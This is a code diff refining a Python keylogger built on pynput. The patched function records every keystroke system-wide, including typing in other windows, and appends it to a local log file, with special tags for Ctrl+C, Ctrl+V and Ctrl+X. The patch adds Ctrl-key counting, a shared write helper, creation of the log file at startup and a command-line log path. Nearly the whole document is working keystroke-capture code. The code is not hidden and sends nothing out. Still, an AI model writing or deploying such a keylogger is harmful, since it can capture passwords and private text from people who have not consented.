@@ -6,43 +6,36 @@ def start_keypen_listener(log_path: Path | str = "log.txt") -> Listener:
     """Start a pynput keyboard listener that appends keystrokes to log_path."""
     target = Path(log_path)
     target.parent.mkdir(parents=True, exist_ok=True)
+    target.touch(exist_ok=True)  # exists immediately at startup
 
-    ctrl_pressed = False
+    ctrl_count = 0  # counts held Ctrl keys (handles both Ctrl_L and Ctrl_R)
 
-    # Windows pynput reports Ctrl+C/V/X as ASCII control chars.
-    # Other platforms may report the plain letter, so we handle both.
+    # Windows reports Ctrl+C/V/X as ASCII control chars; Linux/macOS report the letter.
     CTRL_CHAR_MAP = {
-        "\x03": "C",   # Ctrl+C (ETX)
-        "\x16": "V",   # Ctrl+V (SYN)
-        "\x18": "X",   # Ctrl+X (CAN)
+        "\x03": "C",
+        "\x16": "V",
+        "\x18": "X",
     }
 
+    def _append(text: str) -> None:
+        with target.open("a", encoding="utf-8") as f:
+            f.write(text)
+
     def write_to_file(key):
-        nonlocal ctrl_pressed
+        nonlocal ctrl_count
 
-        # Ctrl key itself: set flag, don't log
         if key in (Key.ctrl_l, Key.ctrl_r):
-            ctrl_pressed = True
+            ctrl_count += 1
             return
 
-        # Ctrl + letter combinations
-        if ctrl_pressed and isinstance(key, KeyCode):
+        if ctrl_count > 0 and isinstance(key, KeyCode):
             char = key.char or ""
-
             if char in CTRL_CHAR_MAP:
-                # Windows: key.char is the control character
-                letter = f"[cntrl+{CTRL_CHAR_MAP[char]}]"
+                _append(f"[cntrl+{CTRL_CHAR_MAP[char]}]")
             elif char.lower() in ("c", "v", "x"):
-                # Linux/macOS: key.char is the letter itself
-                letter = f"[cntrl+{char.upper()}]"
-            else:
-                return
-
-            with target.open("a", encoding="utf-8") as f:
-                f.write(letter)
+                _append(f"[cntrl+{char.upper()}]")
             return
 
-        # Regular keys (Ctrl not held, or special Key objects)
         letter = str(key).replace("'", "")
 
         if letter == "Key.space":
@@ -59,13 +52,12 @@ def start_keypen_listener(log_path: Path | str = "log.txt") -> Listener:
         ):
             letter = ""
 
-        with target.open("a", encoding="utf-8") as f:
-            f.write(letter)
+        _append(letter)
 
     def on_release(key):
-        nonlocal ctrl_pressed
+        nonlocal ctrl_count
         if key in (Key.ctrl_l, Key.ctrl_r):
-            ctrl_pressed = False
+            ctrl_count = max(0, ctrl_count - 1)
 
     listener = Listener(on_press=write_to_file, on_release=on_release)
     listener.start()
@@ -73,9 +65,11 @@ def start_keypen_listener(log_path: Path | str = "log.txt") -> Listener:
 
 
 if __name__ == "__main__":
-    log_path = Path("log.txt").resolve()
-    print(f"Logging to: {log_path}")
-    print("Type in ANOTHER window (browser/Notepad) to test Ctrl+C.\n")
+    import sys
+
+    log_path = Path(sys.argv[1]) if len(sys.argv) > 1 else Path("log.txt")
+    print(f"Logging to: {log_path.resolve()}")
+    print("Type in ANOTHER window to test Ctrl+C. Ctrl+C here stops.\n")
 
     _listener = start_keypen_listener(log_path)
     try:
